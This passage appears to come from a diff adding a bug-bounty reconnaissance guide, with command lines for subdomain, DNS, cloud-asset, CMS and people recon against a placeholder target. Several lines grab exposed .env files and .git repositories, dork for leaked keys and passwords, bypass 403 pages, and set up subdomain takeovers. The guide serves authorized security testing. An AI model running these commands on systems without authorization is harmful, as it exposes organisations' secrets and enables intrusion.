+ | sed 's/\*\.//g' | sort -u > subdomains.txt
+
+# 2. DNS RESOLUTION
+echo "[2/10] DNS Resolution..."
+cat subdomains.txt | dnsx -silent -resp-only | sort -u > resolved.txt
+
+# 3. ALIVE CHECK + TECH
+echo "[3/10] Alive Check + Technology..."
+cat resolved.txt | httpx -silent -title -tech-detect -status-code -web-server \
+  -content-length -o alive_full.txt
+cat alive_full.txt | awk '{print $1}' > alive.txt
+
+# 4. WAYBACK URLS
+echo "[4/10] Wayback Machine URLs..."
+echo "$TARGET" | waybackurls | sort -u > wayback.txt 2>/dev/null
+gau "$TARGET" --subs --o gau.txt 2>/dev/null
+cat wayback.txt gau.txt 2>/dev/null | sort -u > all_urls.txt
+
+# 5. JS FILES
+echo "[5/10] JS File Discovery..."
+cat all_urls.txt | grep '\.js$' | sort -u > js_files.txt
+cat alive.txt | while read url; do
+  curl -s "$url" | grep -oP 'src="([^"]+\.js)"' | cut -d'"' -f2 | sed "s|^|$(dirname "$url")/|" >> js_files.txt
+done
+sort -u js_files.txt -o js_files.txt
+
+# 6. DIRECTORY FUZZING
+echo "[6/10] Directory Fuzzing (light)..."
+cat alive.txt | while read url; do
+  echo "$url" | feroxbuster --stdin --silent -w /usr/share/seclists/Discovery/Web-Content/common.txt -x php,html,js -n -q >> dirs.txt 2>/dev/null
+done
+
+# 7. PARAMETER DISCOVERY
+echo "[7/10] Parameter Discovery..."
+cat all_urls.txt | unfurl keys | sort -u > params_passive.txt
+
+# 8. GITHUB DORKING
+echo "[8/10] GitHub Dork Queries Saved..."
+echo "org:$TARGET password" > github_dorks.txt
+echo "org:$TARGET secret" >> github_dorks.txt
+echo "org:$TARGET api_key" >> github_dorks.txt
+echo "org:$TARGET filename:.env" >> github_dorks.txt
+echo "\"$TARGET\" password" >> github_dorks.txt
+
+# 9. PORT SCAN
+echo "[9/10] Port Scanning..."
+naabu -host "$TARGET" -top-ports 1000 -silent -o ports.txt 2>/dev/null
+
+# 10. SCREENSHOTS
+echo "[10/10] Screenshots..."
+cat alive.txt | httpx -silent -ss -srd screenshots/ 2>/dev/null
+
+echo "[✓] RECON COMPLETE!"
+echo "  Subdomains: $(wc -l < subdomains.txt)"
+echo "  Alive:      $(wc -l < alive.txt)"
+echo "  URLs:       $(wc -l < all_urls.txt)"
+echo "  JS Files:   $(wc -l < js_files.txt)"
+echo "  Params:     $(wc -l < params_passive.txt)"
+```
+
+---
+
+PHASE 14: RECON OUTPUT ENRICHMENT
+
+14.1 Useful Post-Recon Commands
+
+```bash
+# Extract unique domains from all URLs
+cat all_urls.txt | unfurl domains | sort -u | grep -v "\.png$\|\.jpg$\|\.css$\|\.woff" > all_domains.txt
+
+# Find WordPress sites
+cat alive.txt | while read url; do curl -s "$url/robots.txt" | grep -i wordpress && echo "$url"; done
+
+# Find .git exposed
+cat alive.txt | while read url; do curl -s -o /dev/null -w "%{http_code}" "$url/.git/HEAD" | grep 200 && echo "$url/.git/HEAD"; done
+
+# Find .env exposed
+cat alive.txt | while read url; do curl -s "$url/.env" | grep -i "DB_\|APP_KEY\|SECRET" && echo "$url/.env"; done
+
+# CORS misconfiguration check
+cat alive.txt | while read url; do curl -s -H "Origin: https://evil.com" -I "$url" 2>/dev/null | grep "Access-Control-Allow-Origin:.*evil.com" && echo "CORS BUG: $url"; done
+
+# Find open redirects from Wayback
+cat all_urls.txt | grep "redirect=\|url=\|next=\|return=\|to=\|goto=\|target=\|redir=" > redirect_params.txt
+
+# Find forgotten backup files
+cat all_urls.txt | grep -iE "\.bak$|\.old$|\.backup$|\.sql$|\.tar$|\.gz$|\.zip$|\.7z$|\.rar$" > backup_files.txt
+
+# Find exposed admin panels
+cat alive.txt | while read url; do echo "$url/admin"; echo "$url/wp-admin"; echo "$url/administrator"; done | httpx -silent -mc 200,302,401,403 > admin_panels.txt
+```
+
+---
+
+PHASE 15: QUICK CHEATSHEET — ONE-LINERS
+
+```
+# Fastest subdomain enum
+subfinder -d TARGET.com -silent | sort -u > subs.txt
+
+# Wayback URLs + filter
+echo TARGET.com | waybackurls | grep -vE '\.(png|jpg|jpeg|gif|css|svg|ico|woff|woff2|ttf|eot)' | sort -u > urls.txt
+
+# Live hosts + titles
+cat subs.txt | httpx -silent -title -status-code -o alive.txt
+
+# All params from all URLs
+cat urls.txt | unfurl keys | sort -u > params.txt
+
+# S3 buckets
+s3scanner scan --bucket $(echo TARGET-{prod,dev,staging,test,backup,assets,media,uploads} | tr ' ' ',')
+
+# Extract emails
+cat urls.txt | grep -oP '[a-zA-Z0-9._%+-]+@TARGET\.com' | sort -u > emails.txt
+
+# Find login pages
+cat alive.txt | httpx -silent -match-string 'login|signin|logon|sign-in'
+
+# CORS test
+curl -s -H "Origin: https://evil.com" -I https://TARGET.com 2>/dev/null | grep "Access-Control"
+
+# SSL subdomains from crt.sh
+curl -s "https://crt.sh/?q=%25.TARGET.com&output=json" | jq -r '.[].name_value' | sort -u
+```
+
+---
+
+PHASE 16: DNS RECORD DEEP DIVE
+
+16.1 All Record Types
+
+```bash
+# COMPLETE DNS ENUMERATION
+dig TARGET.com ANY @8.8.8.8
+dig TARGET.com A +short            # IPv4 addresses
+dig TARGET.com AAAA +short         # IPv6 addresses
+dig TARGET.com MX +short           # Mail servers
+dig TARGET.com NS +short           # Name servers
+dig TARGET.com TXT +short          # SPF/DKIM/DMARC/internal info
+dig TARGET.com CNAME +short        # Aliases
+dig TARGET.com SOA +short          # Zone admin info
+dig TARGET.com PTR +short          # Reverse DNS
+dig TARGET.com SRV +short          # Service records
+
+# ZONE TRANSFER (rare but golden)
+dig AXFR TARGET.com @ns1.TARGET.com
+dig AXFR TARGET.com @$(dig NS TARGET.com +short | head -1)
+
+# DNSRECON
+dnsrecon -d TARGET.com -t std -o dnsrecon_std.json
+dnsrecon -d TARGET.com -t axfr          # Zone transfer attempt
+dnsrecon -d TARGET.com -t brt -D subdomains.txt  # Bruteforce
+
+# DNSENUM
+dnsenum TARGET.com
+
+# DNSX (batch resolution)
+cat subs.txt | dnsx -a -aaaa -cname -mx -ns -soa -txt -resp -o dns_records.json
+
+# REVERSE DNS on IP ranges
+for ip in $(seq 1 254); do dig -x TARGET_IP_BASE.$ip +short; done
+
+# DMARC/SPF analysis → reveals email services
+dig TXT _dmarc.TARGET.com +short     # DMARC policy → email security posture
+dig TXT TARGET.com +short | grep spf  # SPF → authorized mail servers
+dig TXT google._domainkey.TARGET.com  # DKIM key
+
+# SUBDOMAIN TAKEOVER CHECK
+cat subs.txt | nuclei -t ~/nuclei-templates/takeovers/ -o takeovers.txt
+cat subs.txt | subzy run --targets - --hide_fails --verify_ssl
+# Manual: check CNAME records pointing to unclaimed cloud services:
+# *.cloudfront.net, *.s3.amazonaws.com, *.azurewebsites.net, *.herokuapp.com
+dig CNAME sub.TARGET.com +short    # If points to unclaimed service → takeover!
+```
+
+16.2 DNS-Based Internal Recon
+
+```
+# What DNS reveals about infrastructure:
+  - A records    → Web servers, load balancers, CDN IPs
+  - MX records   → Email provider (GSuite, O365, self-hosted)
+  - NS records   → DNS hosting, potential zone transfer targets
+  - TXT records  → SPF (email servers), DMARC, DKIM, verification tokens
+  - CNAME        → Aliases, CDN behind-the-scenes, takeover opportunities  
+  - SOA          → Admin email, zone refresh timing
+  - SRV          → AD/LDAP (Port 389/636), SIP (5060), XMPP (5222)
+```
+
+---
+
+PHASE 17: WHOIS & REGISTRAR RECON
+
+```bash
+# WHOIS Information
+whois TARGET.com                          # Registration details
+whois $(dig TARGET.com +short | head -1)  # IP whois → hosting provider
+
+# WHAT WHOIS REVEALS:
+  - Registrant name, org, email, phone → social engineering
+  - Registration/expiry dates → domain age
+  - Name servers → DNS infrastructure
+  - Registrar → useful for domain transfer attacks
+  - Historical: whois history via whoxy.com / domaintools
+
+# REGISTRAR DORKING
+  # If TARGET uses same registrar for other domains → related assets
+  # Check name servers → often shared across organization
+  # Admin/tech contact emails → pivot to other domains
+```
+
+---
+
+PHASE 18: CDN / WAF DETECTION & BYPASS
+
+18.1 CDN Detection
+
+```bash
+# CDNCHECK
+cdncheck -l resolved.txt -o cdn_domains.txt
+
+# MANUAL CDN DETECTION
+# Check if domain resolves to known CDN IPs:
+# Cloudflare:    104.16.0.0 - 104.31.255.255
+# CloudFront:    *.cloudfront.net CNAME
+# Akamai:        edgesuite.net, edgekey.net
+# Fastly:        fastly.net, global.ssl.fastly.net
+# Incapsula:     incapsula.com
+
+# CDN BYPASS TECHNIQUES FOR RECON:
+# 1. Find origin IP via historical DNS:
+     curl -s "https://securitytrails.com/domain/TARGET.com/history/a"
+     # OR: https://dnsdb.info / https://dnshistory.org
+
+# 2. Check for direct IP access via SSL certs:
+     curl -s "https://crt.sh/?q=TARGET.com&output=json" | jq -r '.[].name_value'
+     # Look for IP addresses, internal names, non-CDN hostnames
+
+# 3. subdomain that bypass CDN:
+     # direct.TARGET.com, origin.TARGET.com, cdn-bypass.TARGET.com
+
+# 4. Check non-standard ports:
+     naabu -host TARGET.com -p 80,443,8080,8443,9090,9443 -silent
+
+# 5. Foreign IP space — CDN often only protects certain regions
+     # Use VPN/proxy from different country → may hit origin directly
+```
+
+18.2 WAF Detection
+
+```bash
+# WAFW00F
+wafw00f TARGET.com
+wafw00f -l alive.txt -o waf_results.json
+
+# MANUAL WAF DETECTION:
+# Send basic XSS payload → check response for WAF signs:
+curl -s "https://TARGET.com/?q=<script>alert(1)</script>" -I | grep -i "cloudflare|akamai|incapsula|sucuri|f5|barracuda|fortinet|imperva|aws"
+
+# COMMON WAF HEADERS:
+  X-CDN: Cloudflare / Incapsula
+  X-Sucuri-ID / Sucuri/Cloudproxy
+  Server: cloudflare / AkamaiGHost
+  X-Akamai-Transformed
+  CF-Ray / __cfduid (Cloudflare cookies)
+```
+
+---
+
+PHASE 19: VHOST DISCOVERY
+
+```bash
+# Virtual host brute-force (multiple websites on same IP)
+# Get target IPs first:
+dig A TARGET.com +short > target_ips.txt
+
+# VHOST FUZZING:
+ffuf -u https://TARGET.com -H "Host: FUZZ.TARGET.com" -w subdomains-top1million.txt -fc 301,302 -o vhost.json
+ffuf -u https://TARGET.com -H "Host: FUZZ.TARGET.com" -w subdomains-top1million.txt -fs <default_response_size>
+gobuster vhost -u https://TARGET.com -w subdomains.txt --append-domain
+
+# Also test on IP directly (bypass DNS):
+ffuf -u https://TARGET_IP -H "Host: FUZZ.TARGET.com" -w subdomains.txt
+
+# TEST HOST HEADER INJECTION for recon:
+# If Host header accepted changes, may reveal internal/admin sites:
+curl -s -H "Host: admin.TARGET.com" https://TARGET.com/
+curl -s -H "Host: internal.TARGET.com" https://TARGET.com/
+```
+
+---
+
+PHASE 20: CMS & TECHNOLOGY-SPECIFIC DEEP DIVE
+
+20.1 WordPress Recon
+
+```bash
+# WORDPRESS DETECTION
+curl -s https://TARGET.com/ | grep -i "wp-content\|wp-includes\|wordpress"
+curl -s https://TARGET.com/license.txt | head    # WP version in license
+curl -s https://TARGET.com/readme.html           # WP version + install info
+
+# WPSCAN
+wpscan --url https://TARGET.com --enumerate p,vt,tt,u --api-token TOKEN
+wpscan --url https://TARGET.com --enumerate vp    # Vulnerable plugins
+
+# WP JSON endpoints (no auth!)
+curl -s https://TARGET.com/wp-json/wp/v2/users    # User enumeration!
+curl -s https://TARGET.com/wp-json/wp/v2/posts    # Post listing
+curl -s https://TARGET.com/wp-json/               # All available routes!
+
+# XMLRPC
+curl -s -X POST https://TARGET.com/xmlrpc.php -d '<methodCall><methodName>system.listMethods</methodName></methodCall>'
+
+# WP-CRON & DEBUG
+curl -s https://TARGET.com/wp-cron.php
+curl -s https://TARGET.com/?debug=1
+```
+
+20.2 Drupal / Joomla / Magento / Shopify
+
+```bash
+# DRUPAL
+curl -s https://TARGET.com/CHANGELOG.txt
+curl -s https://TARGET.com/user/login
+droopescan scan drupal -u https://TARGET.com
+
+# JOOMLA
+curl -s https://TARGET.com/administrator/manifests/files/joomla.xml
+curl -s https://TARGET.com/README.txt
+joomscan -u https://TARGET.com
+
+# MAGENTO
+curl -s https://TARGET.com/magento_version
+
+# SHOPIFY
+curl -s https://TARGET.com/admin → redirect to Shopify login
+curl -s https://TARGET.com/sitemap.xml | grep -i shopify
+```
+
+20.3 General CMS / Framework Detection
+
+```bash
+# WHATWEB (deep detection)
+whatweb -a 3 https://TARGET.com --log-json=whatweb.json
+
+# CMSEEK
+cmseek -u https://TARGET.com --batch
+
+# SPECIFIC FRAMEWORK FINGERPRINTS:
+# Laravel:    APP_KEY in .env; /_ignition/health-check
+# Django:     /admin/; CSRF token: csrfmiddlewaretoken
+# Rails:      authenticity_token in forms; /rails/info/routes
+# Spring:     /actuator; Whitelabel Error Page
+# Express:    x-powered-by: Express header
+# ASP.NET:    __VIEWSTATE in forms; /trace.axd
+# Flask:      Werkzeug debugger pin; /console
+# Next.js:    __NEXT_DATA__ in source; /_next/
+```
+
+---
+
+PHASE 21: EMAIL & PEOPLE RECON
+
+```bash
+# HUNTER.IO
+curl -s "https://api.hunter.io/v2/domain-search?domain=TARGET.com&api_key=KEY" | jq
+
+# THEHARVESTER
+theHarvester -d TARGET.com -b google,linkedin,bing,yahoo,baidu -f harvester.html
+
+# PHONEBOOK.CZ
+curl -s "https://phonebook.cz/TARGET.com"
+
+# SKYMEM
+curl -s "https://www.skymem.info/srch?q=TARGET.com&ss=home" | grep -oP '[a-zA-Z0-9._%+-]+@TARGET\.com'
+
+# EMAIL FORMAT GUESSING
+# Common patterns: first@TARGET.com, first.last@TARGET.com, 
+#   first_initial.last@TARGET.com, flast@TARGET.com
+
+# LINKEDIN RECON
+# Search employees for tech stack clues:
+#   "TARGET.com" DevOps → tools used
+#   "TARGET.com" "Senior Engineer" → technology stack
+#   "TARGET.com" "Security" → bug bounty contacts
+```
+
+---
+
+PHASE 22: SHODAN / CENSYS DEEP SEARCH
+
+```bash
+# SHODAN CLI
+shodan domain TARGET.com
+shodan search "hostname:TARGET.com" --fields ip_str,port,org,hostnames
+shodan search "org:'TARGET Corp'" --fields ip_str,port,hostnames
+shodan search "ssl:TARGET.com" --fields ip_str,port
+
+# SHODAN WEB
+https://www.shodan.io/search?query=hostname%3A%22TARGET.com%22
+https://www.shodan.io/search?query=org%3A%22TARGET+Corp%22
+https://www.shodan.io/search?query=ssl%3A%22TARGET.com%22
+
+# INTERESTING SHODAN QUERIES:
+  "title:502" hostname:TARGET.com        # Gateway errors
+  "X-Powered-By" hostname:TARGET.com     # Tech stack
+  "port:8443" hostname:TARGET.com"        # Alternative admin ports
+  "port:27017" org:"TARGET"              # MongoDB exposed
+  "port:6379" org:"TARGET"              # Redis exposed
+  "port:9200" org:"TARGET"              # Elasticsearch exposed
+  "product:Apache" hostname:TARGET.com   # Apache servers
+
+# CENSYS
+censys search "services.tls.certificates.leaf_data.names: TARGET.com"
+censys search "dns.names: TARGET.com"
+
+# FOFA
+https://fofa.info/result?qbase64=ZG9tYWluPSJUQVJHRVQuY29tIg==
+```
+
+---
+
+PHASE 23: RESPONSE HEADER ANALYSIS
+
+```bash
+# EXTRACT ALL RESPONSE HEADERS
+cat alive.txt | httpx -silent -include-response-header -o headers.txt
+
+# INTERESTING HEADERS TO SEARCH:
+  Server:              → Web server + version (Apache/2.4.41, nginx/1.18.0)
+  X-Powered-By:        → Tech stack (PHP/7.4, Express, ASP.NET)
+  X-Generator:         → CMS (WordPress 5.8, Drupal 9)
+  X-Drupal-Cache:      → Drupal specific
+  X-Drupal-Dynamic-Cache:
+  X-Frame-Options:     → Clickjacking protection
+  X-Content-Type-Options: → MIME sniffing protection
+  Content-Security-Policy: → CSP analysis
+  Strict-Transport-Security: → HSTS
+  X-XSS-Protection:    → Legacy XSS filter
+  Set-Cookie:          → Session cookies → HttpOnly? Secure? SameSite?
+  Access-Control-*:    → CORS configuration
+  X-Amz-*:             → AWS services
+  X-Cache / X-Cache-Hit: → CDN/caching
+  X-Runtime:           → Rails response time
+  X-Varnish:           → Varnish cache
+  CF-*:                → Cloudflare
+  X-AspNet-Version:    → ASP.NET version
+  X-Robots-Tag:        → Crawling directives
+  Content-Length:      → Response size → filter false positives in fuzzing
+  
+# DEFAULT RESPONSE SIZE (for virtual host fuzzing)
+httpx -l alive.txt -silent -content-length -o default_sizes.txt
+```
+
+---
+
+PHASE 24: HTTP METHOD & OPTIONS ENUMERATION
+
+```bash
+# HTTP METHODS CHECK
+cat alive.txt | httpx -silent -method -o methods.txt
+
+# MANUAL OPTIONS CHECK
+curl -s -X OPTIONS https://TARGET.com/ -I | grep "Allow:"
+curl -s -X OPTIONS https://TARGET.com/api/ -I | grep "Allow:"
+
+# TEST ALL METHODS
+# PUT (upload):
+curl -X PUT https://TARGET.com/uploads/test.txt -d "test" -v
+# DELETE:
+curl -X DELETE https://TARGET.com/test.txt -v
+# PATCH:
+curl -X PATCH https://TARGET.com/api/user -d '{"name":"test"}' -v
+# TRACE (XST attack):
+curl -X TRACE https://TARGET.com/ -v
+# CONNECT:
+curl -X CONNECT https://TARGET.com:443 -v
+```
+
+---
+
+PHASE 25: FUZZING ENHANCED
+
+```bash
+# API FUZZING (specific paths)
+cat alive.txt | while read url; do
+  ffuf -u "$url/FUZZ" -w /usr/share/seclists/Discovery/Web-Content/api/objects.txt -mc 200 -o api_fuzz.txt
+done
+
+# FILE EXTENSION FUZZING
+ffuf -u https://TARGET.com/index.FUZZ -w extensions.txt -mc 200
+# Extensions: php,php5,php7,phtml,asp,aspx,ashx,asmx,jsp,jspx,cfm,cfc,py,pl,cgi,rb,do,action,html,shtml
+
+# PARAMETER VALUE FUZZING (LFI/SQLi/SSRF probes)
+ffuf -u "https://TARGET.com/page?file=FUZZ" -w lfi.txt
+ffuf -u "https://TARGET.com/page?id=FUZZ" -w sqli.txt
+
+# 403 BYPASS TECHNIQUES
+curl -s https://TARGET.com/admin -H "X-Forwarded-For: 127.0.0.1"
+curl -s https://TARGET.com/admin -H "X-Forwarded-Host: 127.0.0.1"
+curl -s https://TARGET.com/admin -H "X-Original-URL: /admin"
+curl -s https://TARGET.com/admin -H "X-Rewrite-URL: /admin"
+curl -s https://TARGET.com/anything -H "X-Original-URL: /admin"
+curl -s "https://TARGET.com/admin;.js"
+curl -s "https://TARGET.com/admin%00"
+curl -s "https://TARGET.com/ADMIN"
+curl -s "https://TARGET.com/admin/"
+curl -s "https://TARGET.com/admin/..;/"
+
+# RATE LIMIT TESTING
+# Burp Intruder / Turbo Intruder to test rate limits
+```
+
+---
+
+PHASE 26: COOKIE & SESSION ANALYSIS
+
+```bash
+# COLLECT COOKIES FROM ALL ALIVE HOSTS
+cat alive.txt | while read url; do
+  curl -s -I "$url" 2>/dev/null | grep -i "set-cookie"
+done > cookies.txt
+
+# ANALYZE COOKIE ATTRIBUTES:
+  # HttpOnly → JS can't access → XSS protection
+  # Secure  → HTTPS only
+  # SameSite → Strict/Lax/None → CSRF protection
+  # Domain   → Scope (.TARGET.com = all subdomains)
+  # Path     → Scope (/ = entire site)
+  # Expires/Max-Age → Session vs persistent
+
+# SESSION COOKIE ANALYSIS:
+  # PHPSESSID → PHP sessions
+  # JSESSIONID → Java/Tomcat
+  # ASP.NET_SessionId → ASP.NET
+  # _session_id → Rails
+  # sessionid / session → Django/Flask
+  # connect.sid → Express/Node
+  # wordpress_logged_in → WordPress
+  # Session cookie entropy → predictable? → session hijacking
+```
+
+---
+
+PHASE 27: ADVANCED ATTACK PATHS — MODERN RECON (2024-2026)
+
+27.1 Subdomain Permutation (2024 Meta)
+```bash
+# ALTERX — pattern-based permutation (-enrich learns words from your input subs)
+alterx -l subs.txt -enrich -o perms.txt
+alterx -l subs.txt -p '{{sub}}-{{word}}.{{suffix}}' -w words.txt
+
+# GOTATOR — depth + number permutations
+gotator -sub subs.txt -perm perm_words.txt -depth 1 -numbers 10 -md > perms.txt
+
+# DNSGEN — smart permutations (dev-, -api, staging2, etc.)
+cat subs.txt | dnsgen - > perms.txt
+
+# RESOLVERS — build a trusted resolver list ONCE, reuse forever
+dnsvalidator -tL https://public-dns.info/nameservers.txt -threads 100 -o resolvers.txt
+
+# PUREDNS — resolve + WILDCARD filtering (kills wildcard noise, MANDATORY)
+puredns resolve perms.txt -r resolvers.txt -w resolved.txt --wildcard-batch 1000000
+puredns bruteforce /usr/share/seclists/Discovery/DNS/subdomains-top1million-110000.txt TARGET.com -r resolvers.txt -w brute.txt
+
+# SHUFFLEDNS (massdns wrapper) for huge wordlists
+shuffledns -d TARGET.com -w big.txt -r resolvers.txt -mode bruteforce -o shuffled.txt
+```
+
+27.2 ASN / IP Space Enumeration
+```bash
+asnmap -d TARGET.com -silent              # domain → ASN
+echo AS12345 | asnmap -silent             # ASN → CIDRs
+metabigor net --org "Target Inc" -v       # org → CIDRs (no API key)
+whois -h whois.radb.net -- '-i origin AS12345' | grep -E "^route" | awk '{print $2}'
+# bgp.he.net → https://bgp.he.net/AS12345#_prefixes (prefixes + peers)
+# REVERSE WHOIS (find OTHER assets by registrant):
+#   whoxy.com API / viewdns.info/reversewhois / DomainTools IRIS
+# REVERSE IP (co-hosted sites → lateral surface):
+#   viewdns.info/reverseip / hackertarget.com/reverse-ip-lookup
+```
+
+27.3 Certificate Transparency — Deep
+```bash
+curl -s "https://crt.sh/?q=%25.TARGET.com&output=json" | jq -r '.[].name_value' | tr ',' '\n' | sed 's/\*\.//g' | sort -u
+curl -s "https://api.certspotter.com/v1/issuances?domain=TARGET.com&include_subdomains=true&expand=dns_names" | jq -r '.[].dns_names[]' | sort -u
+# CENSYS — search by ORG (finds OTHER domains of the same company!)
+censys search 'parsed.subject.organization: "Target Inc"' --index-type certificates -o org_certs.json
+# FACEBOOK CT MONITORING — developers.facebook.com/tools/ct/ → subscribe
+# → alerts for EVERY new cert issued → new subdomains in near real time
+```
+
+27.4 Cloud Asset Hunting
+```bash
+# BUCKET PERMUTATION + SCAN
+cloud_enum -k target -k targetinc -k target-app
+s3scanner -bucket-file buckets.txt    # or: s3scanner scan --buckets-file buckets.txt
+# Wordlist ideas: target, target-dev, target-backup, target-assets, target-public
+
+# FIREBASE RTDB OPEN CHECK (instant P1/P2 if open)
+curl -s "https://PROJECT.firebaseio.com/.json" | head -c 500
+# JSON data back (NOT "Permission denied") → OPEN DATABASE
+
+# EXPOSED .git (check EVERY alive host)
+curl -s https://SUB.TARGET.com/.git/HEAD
+# "ref: refs/heads/main" → git-dumper https://SUB/.git/ ./dump
+# && cd dump && git checkout . && trufflehog git file://. --only-verified
+
+# LOW-HANGING FILES (fuzz on all hosts)
+# /.env /.env.bak /.svn/entries /.hg/ /.DS_Store /.git/config
+# /web.config.bak /config.php~ /wp-config.php.bak /.idea/ /.vscode/
+```
+
+27.5 Subdomain Takeover — 2024 Fingerprints
+| Service      | CNAME target                     | Error fingerprint                               |
+|--------------|----------------------------------|-------------------------------------------------|
+| AWS S3       | *.s3.amazonaws.com               | `NoSuchBucket` / "The specified bucket does not exist" |
+| GitHub Pages | *.github.io                      | "There isn't a GitHub Pages site here."         |
+| Heroku       | *.herokudns.com                  | "No such app" / herokucdn no-such-app page      |
+| Azure        | *.azurewebsites.net / *.cloudapp.net / *.trafficmanager.net / *.blob.core.windows.net / *.azureedge.net | "404 Web Site not found" |
+| Fastly       | *.fastly.net                     | "Fastly error: unknown domain"                  |
+| Pantheon     | *.pantheonsite.io                | "The gods are wise" / 404 unknown site          |
+| Tumblr       | domains.tumblr.com               | "There's nothing here."                         |
+| Surge.sh     | na-west1.surge.sh                | "project not found"                             |
+| Bitbucket    | *.bitbucket.io                   | "Repository not found"                          |
+| Fly.io       | *.fly.dev                        | 404 + fly.io edge headers                       |
+| Webflow      | proxy-ssl.webflow.com            | "The page you are looking for doesn't exist"    |
+| Strikingly   | *.s.strikinglydns.com            | "page not found" + strikingly                   |
+| Tilda        | *.tilda.ws                       | "Please go to ... and try again"                |
+| Readme.io    | *.readme.io                      | "Project doesnt exist"                          |
+| UptimeRobot  | stats.uptimerobot.com            | "page not found"                                |
+```
+VERIFY: dig +short CNAME SUB.TARGET.com → target NXDOMAIN but service
+zone alive → claim it on the service → host PoC page.
+CAUTION 2024+: Vercel/Netlify/Zendesk/Freshdesk/Shopify mostly require
+domain verification now → mark "edge case", verify manually.
+FULL TOP-30 LIST (live-updated): github.com/EdOverflow/can-i-take-over-xyz
+```
+
+27.6 JS Analysis — Next.js & Webpack Leaks (unique to recon)
+```bash
+# NEXT.JS LEAKS
+curl -s https://TARGET/ | grep -o '__NEXT_DATA__.*'   # buildId, props, sometimes KEYS
+curl -s https://TARGET/_next/static/BUILD_ID/_buildManifest.js  # ALL routes!
+# buildId comes from __NEXT_DATA__ → enumerate every page incl. hidden /admin
+
+# WEBPACK CHUNK ENUM: /static/js/<i>.chunk.js for i in $(seq 0 300)
+```
+
+27.7 Wayback / Archive Mining
+```bash
+waybackurls TARGET.com > wayback.txt
+gau TARGET.com --threads 5 > gau.txt
+waymore -i TARGET.com -mode U -oU waymore.txt    # deeper, multi-source
+
+# JUICY EXTENSIONS
+cat wayback.txt gau.txt | grep -iE '\.(json|xml|config|conf|sql|bak|old|backup|zip|tar|gz|env|yml|yaml|log|ini|swp)(\?|$)' | sort -u > juicy_files.txt
+
+# PARAMETER MINING → then ARJUN on mined params
+cat wayback.txt gau.txt | unfurl keys | sort -u > params.txt
+arjun -u https://TARGET/api/endpoint --get -oJ arjun.json
+
+# CDX API DIRECT — find DELETED admin panels / old paths
+curl -s "http://web.archive.org/cdx/search/cdx?url=TARGET.com/*&output=text&fl=original&collapse=urlkey&filter=statuscode:200&filter=original:.*(admin|internal|dashboard|debug|api|config).*" | sort -u
+```
+
+27.8 GitHub / GitLab Dorking
+```
+ORG SECRETS (github.com/search):
+  org:TARGET filename:.env
+  org:TARGET "API_KEY" OR "apikey" OR "secret"
+  org:TARGET extension:json firebase
+  org:TARGET "-----BEGIN RSA PRIVATE KEY-----"
+  org:TARGET filename:.npmrc _auth
+  org:TARGET filename:docker-compose.yml password
+REMOVED-BUT-IN-HISTORY (deleted code still lives in git!):
+  trufflehog github --org=TARGET --only-verified
+  gitleaks detect --source ./clones/ -v
+GISTS: gist.github.com search "TARGET.com" → devs leak tokens in gists
+GITHUB ACTIONS ARTIFACTS: check .github/workflows/* → upload-artifact of
+  build dirs often contains .env / sourcemaps / test creds; public repo
+  artifacts are downloadable by anyone (common 2024+ leak vector)
+GITLAB: gitlab.com/search → same dorks; also enumerate public groups/members
+```
+
+27.9 Email / People Recon
+```
+HUNTER.IO PATTERN: reveals org email format ({f}{last}@target.com)
+PHONEBOOK.CZ: free domain→email dump
+INTELX: intelx.io → emails, creds, leaks, pastes
+LINKEDIN → USERNAMES: employees → build first.last / flast / firstl list
+  → spray ONLY where the program permits (password spraying often OOS!)
+BREACH CORPUS: dehashed / leak-lookup — AUTHORIZED engagements only,
+  check program rules before touching creds
+GRAVATAR ENUM: md5(email) → https://gravatar.com/<md5>.json
+  → confirms email validity + leaks display name / linked profiles
+```
+
+27.10 Tech-Specific Fingerprinting
+```bash
+httpx -l alive.txt -td -silent                 # tech-detect per host
+wappalyzer https://TARGET.com                  # or wappalyzer-cli
+# FAVICON MMH3 HASH → SHODAN (find the SAME product on OTHER domains!)
+python3 -c "import mmh3,requests,codecs;print(mmh3.hash(codecs.encode(requests.get('https://TARGET/favicon.ico').content,'base64')))"
+shodan search "http.favicon.hash:<hash>" --fields ip_str,hostnames
+# BODY HASH SIMILARITY: simhash of / response → cluster unknown hosts
+# CERT CN/SAN ORG MATCH: tlsx -l ips.txt -san -cn -silent | grep -i target
+tlsx -l alive.txt -jarm -silent                # JARM fingerprinting
+# HIDDEN PATHS: /robots.txt /sitemap.xml /sitemap_index.xml
+# /.well-known/security.txt → direct security@ contact + policy URL
+```
+
+27.11 Attack Surface Scoring — Prioritize These First
+```
+SCORE HIGH (hunt first):
+  → Login / SSO / OAuth portals           (P1 potential: ATO chains)
+  → Admin panels: /admin /dashboard /internal /ops /manage /_admin
+  → API hosts: api.* / graphql / v1|v2.*  (BOLA / mass-assignment surface)
+  → dev / stg / uat / qa / test / staging (weaker controls!)
+  → Forgotten marketing / old campaign sites (unpatched CMS)
+  → Parked / expired subdomains (takeover candidates)
+SCORE MEDIUM: static asset hosts, docs, status pages (recon gold: configs)
+SCORE LOW: CDN-fronted main site, heavily tested portals (dupe likely)
+```
+
+27.12 One-Shot Modern Pipeline (2024)
+```bash
+#!/bin/bash
+# usage: ./recon.sh target.com
+T=$1; mkdir -p recon/$T && cd recon/$T
+subfinder -d $T -all -silent -o subs1.txt
+amass enum -passive -d $T -silent -o subs2.txt
+cat subs1.txt subs2.txt | sort -u > subs.txt
+alterx -l subs.txt -enrich -silent -o perms.txt
+puredns resolve perms.txt -r ~/resolvers.txt -w perms_resolved.txt -q
+cat subs.txt perms_resolved.txt | sort -u > all_subs.txt
+dnsx -l all_subs.txt -silent -a -resp -o dns.txt
+httpx -l all_subs.txt -silent -td -sc -cl -title -o alive_full.txt
+cat alive_full.txt | awk '{print $1}' > alive.txt
+katana -list alive.txt -silent -d 2 -jc -kf all -fx -o urls.txt
+nuclei -l alive.txt -tags exposure,config -silent -o exposures.txt
+echo "[+] subs: $(wc -l < all_subs.txt) alive: $(wc -l < alive.txt) urls: $(wc -l < urls.txt)"
+```
+
+---
+
+PHASE 28: DETECTION HEURISTICS CHECKLIST
+
+```
+  [ ] New host NOT behind CDN? (cdncheck) → origin IP leak / direct attack
+  [ ] 401/403 on admin-looking path? → note for auth-bypass hunting
+  [ ] .git/HEAD returns refs? → full source → secrets
+  [ ] Dangling CNAME (NXDOMAIN)? → takeover attempt
+  [ ] __NEXT_DATA__ / _buildManifest.js present? → full route map + props
+  [ ] Firebase URL in JS? → /.json open check immediately
